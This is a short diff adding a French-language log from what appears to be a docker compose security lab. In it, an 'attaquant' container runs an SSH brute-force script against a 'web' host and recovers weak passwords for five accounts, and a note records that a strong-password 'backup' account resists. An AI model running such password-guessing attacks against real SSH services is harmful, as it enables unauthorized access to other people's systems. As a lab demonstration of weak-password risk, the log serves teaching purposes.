@@ -1,0 +1,12 @@
+# docker compose exec attaquant python3 /scripts/brute_ssh.py /tmp/etc-passwd.txt
+[*] Cible web:22
+[*] 5 utilisateur(s) : alice, bob, carla, david, webadmin
+[*] 15 mot(s) de passe à tester
+[+] TROUVÉ  alice : soleil
+[+] TROUVÉ  bob : azerty
+[+] TROUVÉ  carla : letmein
+[+] TROUVÉ  david : 123456
+[+] TROUVÉ  webadmin : motdepasse
+[*] Terminé : 5 compte(s) compromis.
+# (quelques retransmissions « SSH protocol banner » dues au débit ; comptes trouvés ci-dessus)
+# backup (uid 34, mot de passe fort 'Xk9#rT2$pLq7!vB') n'est pas dans la liste brute-forcée et résiste.
